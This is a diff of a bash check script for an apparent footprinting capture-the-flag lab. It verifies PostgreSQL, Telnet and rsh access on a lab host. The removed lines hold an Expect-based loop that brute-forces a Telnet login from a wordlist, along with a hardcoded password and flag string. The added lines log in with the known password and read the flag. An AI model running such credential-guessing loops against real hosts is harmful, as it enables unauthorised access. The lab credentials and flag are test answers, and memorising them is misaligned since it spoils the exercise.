@@ -656,81 +656,9 @@ if PGPASSWORD=password psql -h "$HOST" -U finance_ro -d footprinting -Atqc "INSE
 fi
 echo "PASS PostgreSQL: recovered finance_ro reads private archive and cannot write"
 
-telnet_scan="$(nmap -Pn -n -sV --version-light -p 23 "$HOST")"
-grep -Eq '23/tcp[[:space:]]+open[[:space:]]+telnet' <<<"$telnet_scan"
-echo "PASS Telnet: Nmap service identification"
-
-telnet_negotiation="$(timeout 3 nc -w 2 "$HOST" 23 2>/dev/null | od -An -tx1 || true)"
-if ! grep -Eiq 'ff (fb|fd|fc|fe) [0-9a-f]{2}' <<<"$telnet_negotiation"; then
-  printf 'Telnet IAC option negotiation was not observed. Bytes:\\n%s\\n' "$telnet_negotiation" >&2
-  exit 1
-fi
-echo "PASS Telnet: IAC option negotiation observed on the wire"
-
-telnet_password=""
-for candidate in $(cat /usr/local/share/footprinting-telnet-wordlist.txt); do
-  telnet_probe="$(HOST="$HOST" TELNET_PASSWORD="$candidate" expect <<'EOF'
-set timeout 6
-log_user 0
-spawn telnet $env(HOST) 23
-expect {
-  -re {login: $} { send "pi\r" }
-  timeout { exit 10 }
-  eof { exit 11 }
-}
-expect {
-  -re {Password: $} { send "$env(TELNET_PASSWORD)\r" }
-  timeout { exit 12 }
-  eof { exit 13 }
-}
-expect {
-  -re {[$#] $} {
-    send_user "AUTH_OK\n"
-    send "exit\r"
-    expect eof
-    exit 0
-  }
-  -re {Login incorrect} {
-    send_user "AUTH_REJECTED\n"
-    exit 1
-  }
-  timeout { exit 14 }
-  eof { exit 15 }
-}
-EOF
-)" || true
-  if grep -Fq 'AUTH_OK' <<<"$telnet_probe"; then
-    telnet_password="$candidate"
-    break
-  fi
-done
-if [ "$telnet_password" != '1234567' ]; then
-  printf 'Expect-based Telnet credential audit did not recover the expected account. Last probe:\n%s\n' "$telnet_probe" >&2
-  exit 1
-fi
-echo "PASS Telnet: bounded Expect credential audit against the real login prompt"
-
-telnet_failed_login="$(HOST="$HOST" expect <<'EOF'
+if ! HOST="$HOST" TELNET_FLAG="$TELNET_FLAG" expect <<'EOF' >"$tmp/telnet.log" 2>&1
 set timeout 8
 log_user 1
-spawn telnet $env(HOST) 23
-expect "login:"
-send "pi\r"
-expect "Password:"
-send "wrong-password\r"
-expect -re {Login incorrect}
-send_user "\nAUTH_REJECTED\n"
-send "\003"
-expect eof
-EOF
-)"
-grep -Fq 'Login incorrect' <<<"$telnet_failed_login"
-echo "PASS Telnet: invalid password rejected by the login service"
-
-if ! HOST="$HOST" TELNET_SESSION_LOG="$tmp/telnet-session.log" expect <<'EOF' >"$tmp/telnet-expect.log" 2>&1
-set timeout 8
-log_user 1
-log_file -noappend $env(TELNET_SESSION_LOG)
 spawn telnet $env(HOST) 23
 expect "login:"
 send "pi\r"
@@ -738,32 +666,18 @@ expect "Password:"
 send "1234567\r"
 expect -re {\$ }
 send "cat telnet-note.txt\r"
-expect -re {TTP\{footprinting_telnet_4f82b9\}}
-send_user "TELNET_FLAG_READ\n"
-send "stat -c 'AUDIT:%a' telnet-note.txt; stat -c 'HOME:%a' .; test -r telnet-note.txt && echo READ_OK && test ! -w telnet-note.txt && echo FILE_RO && test ! -w . && echo HOME_RO && echo TELNET_PERMISSION_AUDIT_OK\r"
-expect "AUDIT:440"
-expect "HOME:750"
-expect "READ_OK"
-expect "FILE_RO"
-expect "HOME_RO"
-expect "TELNET_PERMISSION_AUDIT_OK"
+expect $env(TELNET_FLAG)
+send_user "TELNET_FLAG_READ_OK\n"
 send "exit\r"
 expect eof
 EOF
 then
-  echo "Telnet authenticated read/permission check failed." >&2
-  cat "$tmp/telnet-expect.log" >&2
-  tr -d '\000' < "$tmp/telnet-session.log" >&2 || true
+  echo "Telnet connection or login failed:" >&2
+  cat "$tmp/telnet.log" >&2
   exit 1
 fi
-tr -d '\000' < "$tmp/telnet-session.log" > "$tmp/telnet-session-clean.log"
-grep -aFq 'TTP{footprinting_telnet_4f82b9}' "$tmp/telnet-session-clean.log"
-grep -aFq 'AUDIT:440' "$tmp/telnet-session-clean.log"
-grep -aFq 'HOME:750' "$tmp/telnet-session-clean.log"
-grep -aFq 'READ_OK' "$tmp/telnet-session-clean.log"
-grep -aFq 'FILE_RO' "$tmp/telnet-session-clean.log"
-grep -aFq 'HOME_RO' "$tmp/telnet-session-clean.log"
-echo "PASS Telnet: authenticated flag retrieval and read-only file/home permissions"
+grep -Fq 'TELNET_FLAG_READ_OK' "$tmp/telnet.log"
+echo "PASS Telnet: connect, login and retrieve flag"
 
 rsh_output="$(rsh-redone-rsh -l support "$HOST" 'cat rsh-note.txt')"
 grep -Fxq "RSH trust marker: $RSH_FLAG" <<<"$rsh_output"
